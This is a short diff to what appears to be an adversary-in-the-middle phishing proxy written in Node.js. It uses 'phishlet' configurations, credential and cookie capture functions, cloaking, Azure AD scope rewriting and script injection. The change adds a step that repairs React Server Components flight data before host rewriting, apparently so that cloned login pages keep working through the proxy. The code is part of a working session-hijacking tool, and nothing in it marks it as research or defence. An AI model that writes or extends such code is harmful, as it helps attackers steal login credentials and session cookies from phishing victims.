@@ -18,7 +18,7 @@ const tls = require('tls');
 const zlib = require('zlib');
 const { URL } = require('url');
 
-const { streamHtml, rewriteHtml, buildHostMap, mapHost, rewriteUrl, buildTextReplacer, rewriteRequestQuery, rewriteFormBody, rewriteAadScope, unmapUrl } = require('./rewrite');
+const { streamHtml, rewriteHtml, fixRscFlightHtml, buildHostMap, mapHost, rewriteUrl, buildTextReplacer, rewriteRequestQuery, rewriteFormBody, rewriteAadScope, unmapUrl } = require('./rewrite');
 const { rewriteSetCookieList, JarStore, parseCookieHeader } = require('./cookies');
 const { runCapture, runCookieCapture, isAuthRequest, safeJson } = require('./capture');
 const { Cloak } = require('./cloak');
@@ -1505,7 +1505,12 @@ class ProxyServer {
       const injectNonce = (/'nonce-([^']+)'/.exec(cspHeader) || [])[1] || '';
       let out = text;
       try {
-        out = rewriteHtml(text, {
+        // Fix the RSC flight stream first: the row lengths must be recomputed
+        // while each length-prefixed row's declared length still matches its
+        // (upstream) content. The host rewrite inside `rewriteHtml` is
+        // idempotent, so the flight rows are already-safe to pass through it.
+        const flightFixed = fixRscFlightHtml(text, phishlet.rewriteText);
+        out = rewriteHtml(flightFixed, {
           hostMap: phishlet.hostMap,
           policy: phishlet.rewritePolicy,
           injectJs: phishlet.injectJs || '',
